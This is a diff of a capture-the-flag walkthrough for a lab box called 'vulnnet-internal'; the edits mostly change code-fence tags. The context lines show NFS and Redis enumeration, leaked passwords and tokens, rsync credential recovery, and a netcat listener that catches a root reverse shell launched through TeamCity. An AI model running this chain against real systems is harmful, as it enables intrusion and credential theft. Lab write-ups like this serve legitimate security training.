@@ -32,7 +32,7 @@ The observations in this case inform a review of service and share exposure and 
 
 ## Attack Chain Overview
 
-```
+```text
 Port Discovery (22, 111, 139, 445, 873 rsync, 2049 NFS, 6379 Redis, ephemeral)
     
 Anonymous SMB  \shares readable  services flag
@@ -134,7 +134,7 @@ showmount -e $TARGET
 ```
 
 Output:
-```
+```text
 /opt/conf   *
 ```
 
@@ -162,7 +162,7 @@ grep -rEi "pass|key|secret|token" /mnt/nfs_conf/ 2>/dev/null
 ```
 
 Hit on `redis.conf`:
-```
+```text
 requirepass "B65Hx562F@ggAZ@F"
 ```
 
@@ -178,7 +178,7 @@ redis-cli -h $TARGET -a 'B65Hx562F@ggAZ@F'
 ```
 
 ### Enumerate
-```
+```text
 127.0.0.1:6379> INFO
 127.0.0.1:6379> KEYS *
 ```
@@ -186,12 +186,12 @@ redis-cli -h $TARGET -a 'B65Hx562F@ggAZ@F'
 Interesting keys include an `internal flag` value and a list named `authlist`.
 
 ### Grab the internal flag
-```
+```text
 127.0.0.1:6379> GET "internal flag"
 ```
 
 ### Walk the authlist
-```
+```text
 127.0.0.1:6379> LRANGE "authlist" 0 -1
 ```
 
@@ -202,7 +202,7 @@ One entry is a base64 blob. Decode it on the attacker:
 echo "QXV0aG9yaXphdGlvbiBmb3IgcnN5bmM6Ly9yc3luYy1jb25uZWN0QDEyNy4wLjAuMSB3aXRoIHBhc3N3b3JkIEhjZzNIUDY3QFRXQEJjNzJ2Cg==" | base64 -d
 ```
 
-```
+```text
 Authorization for rsync://rsync-connect@127.0.0.1 with password Hcg3HP67@TW@Bc72v
 ```
 
@@ -289,7 +289,7 @@ The module is writable — rsync accepts the upload without a credential for wri
 ssh -i ~/.ssh/id_rsa_vulnnet sys-internal@$TARGET
 ```
 
-```
+```bash
 sys-internal@vulnnet-internal:~$ id
 uid=1000(sys-internal) gid=1000(sys-internal) groups=1000(sys-internal)
 sys-internal@vulnnet-internal:~$ cat user.txt
@@ -313,7 +313,7 @@ ss -tulpn
 ```
 
 Two local-only listeners stand out:
-```
+```text
 LISTEN 127.0.0.1:8111   (TeamCity Server, running as root)
 LISTEN 127.0.0.1:9090   (TeamCity Build Agent)
 ```
@@ -326,7 +326,7 @@ cat ./buildAgent/conf/buildAgent.properties
 ```
 
 It includes an `authorizationToken` (agent-level, not useful for the UI):
-```
+```text
 authorizationToken=b441ad5edaf61a90da0969cb9a2b4079
 ```
 
@@ -365,7 +365,7 @@ cat /TeamCity/logs/catalina.out | grep -A1 -i "super user"
 ```
 
 Sample line:
-```
+```text
 Super user authentication token: 2181062568204067727
 ```
 
@@ -400,7 +400,7 @@ nc -lvnp 4444
 Back in TeamCity UI  _ReverseShell_  **Run**.
 
 The agent executes the script **as root**  callback lands on `nc`:
-```
+```bash
 id
 uid=0(root) gid=0(root) groups=0(root)
 ```
